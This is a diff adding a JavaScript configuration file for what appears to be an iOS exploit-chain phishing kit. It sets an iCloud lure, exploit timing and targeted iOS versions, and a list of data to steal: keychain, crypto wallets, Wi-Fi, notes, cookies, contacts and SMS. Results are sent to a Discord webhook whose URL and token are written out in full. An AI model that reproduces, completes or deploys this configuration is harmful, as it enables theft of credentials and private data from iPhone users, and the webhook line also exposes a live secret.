@@ -1,0 +1,26 @@
+/* generated v11 */
+window.DS_CONFIG = {
+  build: "v11",
+  deviceModel: "",
+  webhook: "https://discord.com/api/webhooks/1574881288052281515/m5Wn_SG2T-l2a8913SzO3zSznugD4EuMr6homslUXKTbegqYtwizTc8H0HOSmqf13M1e",
+  mode: "relay",
+  botName: "iOS chain",
+  deviceTag: "op-01",
+  lure: "icloud",
+  redirectOnFail: "https://www.icloud.com/",
+  watchdogMs: 20000,
+  exploitGraceMs: 300000,
+  workerAckMs: 240000,
+  maxAutoRuns: 2,
+  debug: true,
+  debugToHook: false,
+  stagePings: true,
+  logFlushMs: 6000,
+  logBurst: 8,
+  logMax: 1500,
+  collect: ["keychain","wallets","wifi","notes","cookies","icloud","contacts","sms"],
+  maxFile: 4194304,
+  maxIos:  [26, 3, 0],
+  maxIos18: [18, 7, 5],
+  webenvOnFail: true
+};
